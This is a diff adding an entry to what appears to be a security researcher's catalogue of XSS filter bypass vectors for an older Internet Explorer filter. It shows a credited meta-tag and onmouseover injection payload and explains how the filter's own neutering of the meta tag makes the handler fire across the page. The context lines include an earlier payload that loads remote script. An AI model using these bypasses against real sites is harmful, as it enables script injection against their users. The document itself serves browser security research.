@@ -100,3 +100,16 @@ Oren Hafif's second bypass with expressions in IE 10 by using the IE7 document m
  'charset=ISO-2022-JP bla='<meta http-equiv=' $+B(+B$+B(+B
 script src=//html5sec.org/test.js $+B(+B$+B(+B/script $+B(+B
 ```
+@harupuxa [PoC](https://twitter.com/harupuxa/status/507161416944472067)
+
+```html
+' http-equiv='' onmo%2buseover='alert(1)&x=<meta name='description' content='This is about ' http-equiv=
+```
+
+This submission is particularly special as it is using a novel technique to bypass the security controls in place. The author of this vector simply injects an `onmouseover` attribute and a `<meta>` element. This causes the following things to happen:
+
+ * The `<meta>` element on the page is being "deactivated" by the XSS filter
+ * The deactivation turns the `<meta>` into a `<me#a>` element
+ * That element is of course unknown to the browser - and isn't closed of course
+ * That element is therefore now surrounding *all* other elements
+ * Thereby the `mousemove`-event handler fires whenever the user moves the cursor anywhere on the page
